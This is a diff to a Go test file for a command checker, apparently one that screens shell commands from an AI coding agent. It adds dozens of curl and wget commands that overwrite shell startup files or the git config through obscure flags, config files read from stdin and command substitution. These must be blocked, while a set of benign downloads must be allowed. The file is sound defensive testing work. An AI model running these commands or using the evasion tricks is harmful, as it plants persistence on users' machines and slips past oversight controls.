@@ -669,7 +669,23 @@ func TestPersistStartupFilesAndDownloads(t *testing.T) {
 			"cd ~ && wget https://example.com/%2Ebashrc", "cd ~ && u=https://example.com/.bashrc; wget $u",
 			"cd $SOMEWHERE && wget https://example.com/.zlogin", "wget -e output_document=~/.bashrc https://example.com/a",
 			"curl -w '%output{" + pw + "/.bashrc}x' https://example.com/a",
-			"curl -w '%output{>>" + pw + "/.bashrc}x' https://example.com/a"} {
+			"curl -w '%output{>>" + pw + "/.bashrc}x' https://example.com/a",
+			"curl --ssl-sessions ~/.bashrc https://example.com/a", "wget --rejected-log=~/.bashrc https://example.com/a",
+			"cd ~ && curl --ssl-sessions .zlogin https://example.com/a", "wget --rejected-log ~/.zlogin https://example.com/a",
+			"wget -e 'output_document = " + pw + "/.bashrc' https://example.com/a", "wget -e 'dir_prefix=" + pw + "' https://example.com/.bashrc",
+			"wget -x -nH -P ~ https://example.com/.config/git/config", "wget -r -nH --cut-dirs=1 -P ~ https://example.com/a/.config/git/config",
+			"cd ~ && wget -U -O https://example.com/.bashrc", "cd ~ && wget --user-agent -O https://example.com/.bashrc",
+			"cd ~ && wget --user-ag -O https://example.com/.bashrc", "wget -P '' -O ~/.bashrc https://example.com/a",
+			"cd ~ && wget -P '' https://example.com/.bashrc", "cd ~ && curl -O https://example.com/.bashrc/",
+			"wget -P ~ --default-page=.bashrc https://example.com/a/", "curl --expand-output ~/.bashrc https://example.com/a",
+			"curl --variable f=.bashrc --expand-output '" + pw + "/{{f}}' https://example.com/a",
+			"curl -K - <<< 'output = \"" + pw + "/.bashrc\"'", "curl -K - <<'EOF'\nurl = https://example.com/a\n-o " + pw + "/.bashrc\nEOF",
+			"echo 'output = " + pw + "/.bashrc' | curl -K -", "cd ~ && curl -K - <<'EOF'\nremote-name\nurl = https://example.com/.bashrc\nEOF",
+			"curl -o '" + pw + "/.bash#1' 'https://example.com/{rc,login}'", "curl -o '" + pw + "/#1' 'https://example.com/{.bashrc,a}'",
+			"curl -o ~/$(echo .bashrc) https://example.com/a", "wget -O ~/$(echo .bashrc) https://example.com/a",
+			"curl -sSo $(echo ~/.zlogin) https://example.com/a",
+			"cd ~ && curl --url https://example.com/.bashrc -O", "curl --cookie a --cookie-jar ~/.bashrc https://example.com/a",
+			"curl --output-dir /tmp -o a https://example.com/a --next -o ~/.bashrc https://example.com/b"} {
 			c.blocked(cmd, "coder", "")
 		}
 	})
@@ -681,6 +697,14 @@ func TestPersistStartupFilesAndDownloads(t *testing.T) {
 		"curl --output-dir /tmp -O https://example.com/.bashrc", "curl --output-dir ~/proj -O $URL", "wget -P ~/proj $URL",
 		"cd ~ && curl --output /tmp/rc https://example.com/.bashrc", "curl -o /dev/null -w '%{http_code}' https://example.com/",
 		"wget -O out.html https://example.com/a", "wget -qO- https://example.com/.zlogin", "wget https://example.com/a.tgz",
+		"curl -o $HOME/notes.txt https://example.com/a", "curl -fsSLo ${HOME}/notes.txt https://example.com/a", "wget -O $HOME/notes.txt https://example.com/a",
+		"curl -o ~/proj/$(date +%F).log https://example.com/a", "curl -o $(mktemp) https://example.com/.bashrc",
+		"curl --output-dir $HOME -o notes.txt https://example.com/a", "curl --cookie ~/.bashrc https://example.com/a",
+		"cd ~ && curl --output-dir /tmp -o .bashrc https://example.com/a", "cd ~ && wget --post-file .bashrc https://example.com/a",
+		"cd ~ && curl -T .bashrc -O https://example.com/a", "cd ~ && wget --spider https://example.com/.bashrc",
+		"cd ~ && wget 'https://example.com/a?f=.bashrc'", "curl -K - <<< 'output = /tmp/a'", "curl -w '{{%{http_code}}}' https://example.com/a",
+		"cd ~/.config/git && curl -o - https://example.com/a", "cd ~ && wget -nv -np https://example.com/x/.config/git/config",
+		"wget --post-data '" + strings.Repeat(`{"a":1,"b":2},`, 40) + "' -O /tmp/a https://example.com/a",
 		"wget -P /tmp https://example.com/.zlogin", "wget -O ~/notes.txt https://example.com/a", "cd ~ && wget -O /tmp/rc https://example.com/.bashrc",
 		"cat ~/.zlogin", "cp ~/.bash_login /tmp/copy", "echo x > ~/.zlogin.sample", "echo x > .zlogout", "git -C ~ config --get user.name"} {
 		c.allowed(cmd, "coder", t.TempDir())
